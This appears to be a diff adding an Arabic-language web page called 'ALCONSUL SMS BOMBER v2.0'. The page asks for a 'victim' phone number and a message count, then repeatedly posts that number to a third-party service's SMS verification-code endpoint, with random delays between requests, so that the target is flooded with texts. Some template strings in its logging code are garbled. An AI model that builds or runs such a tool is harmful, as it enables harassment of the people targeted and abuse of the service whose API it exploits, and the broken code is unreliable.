@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ALCONSUL SMS BOMBER v2.0 🎲♟️⊀</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;700;900&display=swap');
+        body { font-family: 'Cairo', sans-serif; background: linear-gradient(135deg, #0a0a0a, #1a0000); color: #ff0000; margin:0; padding:20px; text-align:center; min-height:100vh; }
+        .container { max-width:650px; margin:30px auto; padding:30px; background:rgba(20,0,0,0.95); border:3px solid #ffd700; border-radius:15px; box-shadow:0 0 50px #ff0000; }
+        h1 { color:#ffd700; text-shadow:0 0 20px #ff0000; }
+        input, button { width:100%; padding:16px; margin:12px 0; font-size:18px; border-radius:8px; }
+        input { background:#111; border:2px solid #ffd700; color:#fff; }
+        button { background:linear-gradient(#ff0000,#aa0000); color:#fff; font-weight:900; cursor:pointer; border:none; }
+        .log { background:#000; color:#0f0; padding:15px; height:350px; overflow-y:auto; text-align:left; font-family:monospace; border:1px solid #333; margin:15px 0; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎲♟️⊀ ALCONSUL SMS BOMBER v2.0 🎲♟️⊀</h1>
+        <p>HP 255 G7 - Ryzen 5 3500U</p>
+        
+        <input type="tel" id="number" placeholder="رقم الضحية 01xxxxxxxxx" maxlength="11">
+        <input type="number" id="count" placeholder="عدد الرسائل" value="30" min="1">
+        <button onclick="startBombing()">🚀 بدء الهجوم الآن</button>
+        
+        <div class="log" id="log"></div>
+    </div>
+
+    <script>
+        const APIs = [
+            "https://api.twistmena.com/music/Dlogin/sendCode",
+            // يمكن إضافة APIs أخرى هنا لاحقاً
+        ];
+
+        function log(msg, color = '#0f0') {
+            const logEl = document.getElementById('log');
+            logEl.innerHTML += `<span style="color:\( {color}">[ \){new Date().toLocaleTimeString()}] ${msg}</span><br>`;
+            logEl.scrollTop = logEl.scrollHeight;
+        }
+
+        async function trySend(number) {
+            for (let api of APIs) {
+                try {
+                    const payload = { dial: number, randomValue: Math.random().toString(36).substring(2) };
+                    const res = await fetch(api, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json", "User-Agent": "Mozilla/5.0" },
+                        body: JSON.stringify(payload)
+                    });
+                    if (res.status === 200) return true;
+                } catch (e) {}
+            }
+            return false;
+        }
+
+        async function startBombing() {
+            const number = document.getElementById('number').value.trim();
+            let count = parseInt(document.getElementById('count').value) || 10;
+
+            if (!number || number.length !== 11 || !number.startsWith('01')) {
+                log("❌ رقم غير صحيح! يجب 01xxxxxxxxx", '#ff0000');
+                return;
+            }
+
+            log(`⚡ بدء الهجوم على ${number} | ${count} رسالة`, '#ffd700');
+
+            let success = 0;
+            for (let i = 1; i <= count; i++) {
+                const sent = await trySend(number);
+                if (sent) {
+                    success++;
+                    log(`✅ رسالة ${i} نجحت`, '#00ff00');
+                } else {
+                    log(`⚠️ رسالة ${i} فشلت (API Down)`, '#ffaa00');
+                }
+                await new Promise(r => setTimeout(r, 1600 + Math.random()*1400));
+            }
+
+            log(`📊 انتهى الهجوم | نجاح: \( {success}/ \){count}`, '#ffd700');
+        }
+    </script>
+</body>
+</html>
